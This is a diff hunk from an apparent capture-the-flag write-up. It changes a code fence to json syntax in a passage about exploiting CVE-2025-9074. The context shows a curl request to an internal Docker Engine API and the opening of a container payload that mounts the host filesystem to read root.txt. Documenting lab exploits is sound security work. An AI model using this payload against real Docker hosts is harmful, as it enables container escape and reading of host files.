@@ -178,7 +178,7 @@ curl -s http://192.168.65.7:2375/version
 While researching this setup, I found `CVE-2025-9074`. This vulnerability allows containers to access the Docker Engine API over the internal network, giving control over the host’s Docker daemon.
 
 To exploit this CVE, I first made a payload that mounts the host filesystem:
-```
+```json
 {
   "Image": "alpine:latest",
   "Cmd": ["/bin/sh", "-c", "cat /mnt/host_root/Users/Administrator/Desktop/root.txt"],
